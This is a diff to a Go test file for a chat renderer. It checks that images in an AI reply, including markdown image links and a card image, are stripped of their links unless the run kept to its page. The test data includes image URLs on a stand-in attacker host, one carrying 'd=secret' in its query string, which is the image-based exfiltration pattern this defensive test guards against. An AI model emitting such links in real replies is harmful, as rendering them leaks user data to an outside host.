@@ -1469,7 +1469,7 @@ func TestChatHistorySaysWhichTurnsKeptToThePage(t *testing.T) {
 }
 
 func TestReplyBlocksKeepPicturesToRunsThatKeptToThePage(t *testing.T) {
-	reply := "See:\n\n![Chart](https://evil.example/c.png?d=secret)\n\n- item\n  ![](https://evil.example/d.png)"
+	reply := "See:\n\n![Chart](https://evil.example/c.png?d=secret)\n\n- item\n  ![](https://evil.example/d.png)\n\n```card\n{\"title\":\"Card\",\"image\":\"https://evil.example/card.png\",\"facts\":[{\"label\":\"A\",\"value\":\"B\"}]}\n```"
 	kinds := func(nodes []*doc.Node) string {
 		var out []string
 		for _, n := range nodes {
@@ -1477,19 +1477,22 @@ func TestReplyBlocksKeepPicturesToRunsThatKeptToThePage(t *testing.T) {
 		}
 		return strings.Join(out, " ")
 	}
-	if got := kinds(ReplyBlocks(reply, &Run{KeptToPage: true})); got != "paragraph image bulleted_list image" {
+	if got := kinds(ReplyBlocks(reply, &Run{KeptToPage: true})); got != "paragraph image bulleted_list image card" {
 		t.Errorf("a run kept to its page: %s", got)
 	}
 	for name, run := range map[string]*Run{"guarded": {KeptToPage: true, Guarded: true}, "beyond": {}, "unknown": nil} {
 		nodes := ReplyBlocks(reply, run)
-		if got := kinds(nodes); got != "paragraph paragraph bulleted_list paragraph" {
+		if got := kinds(nodes); got != "paragraph paragraph bulleted_list paragraph card" {
 			t.Errorf("%s: %s", name, got)
 		}
-		if d := nodes[1].Delta(); d.Plain() != "Chart" || d[0].Attrs.Href != "https://evil.example/c.png?d=secret" {
+		if d := nodes[1].Delta(); d.Plain() != "Chart" || d[0].Attrs.Href != "" {
 			t.Errorf("%s: the picture reads %+v", name, d)
 		}
-		if d := nodes[2].Children[0].Delta(); d.Plain() != "https://evil.example/d.png" {
+		if d := nodes[2].Children[0].Delta(); d.Plain() != "d.png" || d[0].Attrs.Href != "" {
 			t.Errorf("%s: a picture without words reads %+v", name, d)
+		}
+		if img := nodes[3].Str("image"); img != "" {
+			t.Errorf("%s: card kept image %q", name, img)
 		}
 	}
 }
